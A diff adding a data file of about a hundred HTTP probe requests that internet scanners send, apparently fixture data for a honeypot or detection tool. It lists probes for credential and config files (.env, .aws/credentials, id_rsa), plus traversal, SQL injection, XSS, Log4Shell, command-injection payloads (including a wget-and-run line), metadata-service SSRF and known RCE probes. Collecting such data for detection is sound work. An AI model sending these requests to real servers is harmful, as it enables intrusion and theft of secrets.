@@ -1,0 +1,106 @@
+# What scanners ask for, on any server: METHOD TARGET [CONTENT-TYPE BODY]
+GET /.env
+GET /.env.production
+GET /.env.bak
+GET /api/.env
+GET /.git/config
+GET /.git/HEAD
+GET /.svn/entries
+GET /.hg/hgrc
+GET /.aws/credentials
+GET /.ssh/id_rsa
+GET /.docker/config.json
+GET /.npmrc
+GET /.htpasswd
+GET /.htaccess
+GET /.DS_Store
+GET /.vscode/sftp.json
+GET /.bash_history
+GET /wp-login.php
+GET /wp-admin/setup-config.php
+GET /wp-admin/install.php
+GET /wp-config.php.bak
+GET /wp-content/debug.log
+GET /wp-json/wp/v2/users
+GET /xmlrpc.php
+POST /xmlrpc.php text/xml <?xml version="1.0"?><methodCall><methodName>system.listMethods</methodName></methodCall>
+GET /phpinfo.php
+GET /info.php
+GET /phpmyadmin/index.php
+GET /pma/index.php
+GET /adminer.php
+GET /config.php.bak
+GET /config.json
+GET /config.yml
+GET /web.config
+GET /server-status
+GET /actuator/env
+GET /actuator/heapdump
+GET /actuator/gateway/routes
+GET /console/
+GET /manager/html
+GET /solr/admin/info/system
+GET /jenkins/script
+GET /telescope/requests
+GET /_ignition/health-check
+GET /_profiler/phpinfo
+GET /debug/default/view
+GET /debug/pprof/
+GET /elmah.axd
+GET /trace.axd
+GET /backup.sql
+GET /dump.sql
+GET /db.sqlite3
+GET /backup.zip
+GET /www.tar.gz
+GET /id_rsa
+GET /etc/passwd
+GET /..%2f..%2f..%2fetc/passwd
+GET /static/..%252f..%252f..%252fetc/passwd
+GET /cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh
+GET /icons/.%2e/%2e%2e/%2e%2e/etc/passwd
+GET /index.php?page=../../../../etc/passwd
+GET /index.php?file=php://filter/convert.base64-encode/resource=index
+GET /download?file=/etc/passwd
+GET /?q=1'%20OR%20'1'='1
+GET /product?id=1%20UNION%20SELECT%201,2,3
+GET /search?q=<script>alert(1)</script>
+GET /?x=${jndi:ldap://127.0.0.1/a}
+GET /?s=index/%5Cthink%5Capp/invokefunction&function=call_user_func_array&vars[0]=md5&vars[1][]=x
+GET /index.php?-d+allow_url_include%3don+-d+auto_prepend_file%3dphp://input
+GET /shell?cd+/tmp;wget+http://127.0.0.1/a;sh+a
+GET /setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=id&curpath=/
+GET /cgi-bin/luci/;stok=/locale?form=country&operation=write&country=$(id)
+GET /login?redirect=http://127.0.0.1/
+GET /proxy?url=http://169.254.169.254/latest/meta-data/
+POST /vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php application/x-www-form-urlencoded <?php echo md5("a"); ?>
+POST /boaform/admin/formLogin application/x-www-form-urlencoded username=admin&psd=admin
+POST /goform/set_LimitClient_cfg application/x-www-form-urlencoded time1=00:00-00:00&mac=;id;
+POST /GponForm/diag_Form?images/ application/x-www-form-urlencoded XWebPageName=diag&diag_action=ping&dest_host=`id`
+POST /api/jsonws/invoke application/json {"cmd":"{\"/expandocolumn/update-column\":{}}"}
+POST /_ignition/execute-solution application/json {"solution":"a","parameters":{"viewFile":"php://filter/write=convert.base64-decode/resource=a"}}
+POST /ws/v1/cluster/apps/new-application
+POST /graphql application/json {"query":"{__schema{types{name}}}"}
+POST /login application/x-www-form-urlencoded user=admin'--&pass=x
+POST /upload.php application/x-php <?php phpinfo();
+POST /api/users application/vnd.api+json {"role":"admin"}
+POST /struts/index.action %{(#a=1)} a=b
+PUT /test.txt text/plain test
+PUT /poc.jsp application/octet-stream <% out.println(1); %>
+PUT /fileserver/a.txt text/plain a
+PUT /api/v1/users/1 application/json {"role":"admin"}
+PUT /v1/agent/service/register application/json {"ID":"a","Name":"a"}
+PATCH /api/users/1 application/json {"isAdmin":true}
+DELETE /test.txt
+DELETE /api/users/1
+PROPFIND /
+PROPFIND /webdav/
+TRACE /
+TRACK /
+MOVE /fileserver/a.txt
+DEBUG /
+SEARCH /
+CONNECT /
+GET /?PHPSESSID=abc123
+GET /login.php?jsessionid=74B0CB414BD7
+GET /api/session?sessionId=1
